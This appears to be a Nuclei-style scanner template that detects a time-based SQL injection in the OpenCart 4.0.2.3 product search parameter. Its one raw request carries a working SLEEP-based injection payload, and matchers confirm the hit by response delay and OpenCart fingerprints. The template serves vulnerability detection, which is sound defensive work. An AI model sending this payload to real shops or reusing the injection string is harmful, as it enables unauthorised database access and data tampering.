@@ -1,0 +1,43 @@
+id: opencart-core-sqli
+name: OpenCart Core 4.0.2.3 'search' - SQL Injection
+author: s4e-io
+severity: high
+description: Opencart allows SQL Injection via parameter 'search' in /index.php?route=product/search&search=. Exploiting this issue could allow an attacker to compromise the application, access or modify data, or exploit latent vulnerabilities in the underlying database.
+tags:
+- time-based-sqli
+- opencart
+- sqli
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51940
+- https://cxsecurity.com/issue/WLB-2024040004
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- raw:
+  - 'GET /index.php?route=product/search&search='')+AND+(SELECT+8368+FROM+(SELECT(SLEEP(7)))uUDJ)--+Nabb HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=7
+    - contains(body, "Nabb</title>")
+    - status_code == 200
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(header_1, "OCSESSID=") || contains_any(body_1, "opencart.com", "OpenCart is open source", "content=\"OpenCart"))
